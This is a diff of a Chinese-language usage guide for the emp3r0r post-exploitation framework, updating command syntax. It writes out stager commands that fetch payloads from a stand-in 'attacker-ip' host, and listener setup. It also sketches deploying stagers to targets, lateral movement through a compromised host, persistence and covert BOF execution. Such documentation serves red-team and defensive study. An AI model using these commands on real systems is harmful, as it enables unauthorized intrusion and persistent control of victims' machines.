@@ -128,7 +128,7 @@ listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080
 
 1.  **准备**：在控制台中配置 `shellcode_stager`：
     ```bash
-    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080
+    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
     ```
 2.  **监听器设置**：确保运行匹配的独立监听器（例如 `emp3r0r-listener --type http --port 8080`）。
 3.  **部署**：将 stager（可执行文件或 `.so`）传输到目标。
@@ -163,7 +163,7 @@ chmod +x agent
 
 ```bash
 # 在 emp3r0r 控制台
-stager --DOWNLOAD_HOST <compromised-host-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --LISTENER_TYPE http
+shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 3. 将 stager 部署到其他内部目标，它们将从已沦陷主机下载
@@ -196,7 +196,7 @@ listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080
 
 - **内存辅助功能**：
   - 使用 `sysinfo` 快速概览系统。
-  - 使用 `mem://` 前缀进行基于内存的加密文件操作（例如 `put local_file mem://secret`）。
+  - 使用 `mem://` 前缀进行基于内存的加密文件操作（例如 `put --src local_file --dst mem:///secret`）。
 - **横向移动**：使用 `listener` 模块在内部提供 stager/payload。
 - **持久化**：使用 `get_persistence` 模块。
 - **BOF 模块**：使用 **Linux/Windows BOF** 隐蔽地执行小型专用任务。
